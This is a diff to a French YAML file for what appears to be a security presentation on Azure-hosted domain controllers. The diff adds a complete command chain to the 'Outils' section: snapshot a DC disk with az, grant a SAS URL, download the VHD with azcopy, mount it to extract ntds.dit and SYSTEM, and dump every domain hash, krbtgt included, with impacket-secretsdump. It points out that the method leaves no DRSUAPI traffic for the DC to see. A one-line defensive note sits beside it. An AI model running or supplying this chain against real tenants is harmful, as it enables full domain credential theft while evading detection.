@@ -37,5 +37,7 @@ sections:
       - "**Parade** : rôles Azure au strict minimum (PIM), DC hors des abonnements partagés, chiffrement de disque avec clés gérées (CMK)."
   - titre: Outils
     points:
-      - "`az snapshot create` puis `az disk grant-access -s 3600` pour l'URL signée."
-      - "`guestmount` / `7z` sur le VHD, puis `secretsdump.py` avec SYSTEM + ntds.dit."
+
+      - "`az snapshot create -g <rg> -n copie --source <id_du_disque_du_DC>` (un DC éteint d'abord : `az vm deallocate -g <rg> -n <vm>` ; à chaud, le VSS du disque suffit), puis `az snapshot grant-access --duration-in-seconds 3600 --name copie --resource-group <rg>` — URL SAS signée."
+      - "`azcopy cp '<URL SAS>' dc.vhd` puis `guestmount -a dc.vhd -i /mnt/dc --ro` (ou `7z x dc.vhd`) : récupérer `Windows/NTDS/ntds.dit` et `Windows/System32/config/SYSTEM`."
+      - "`impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL` — tous les hash du domaine, `krbtgt` compris, sans un seul échange DRSUAPI vu du DC."
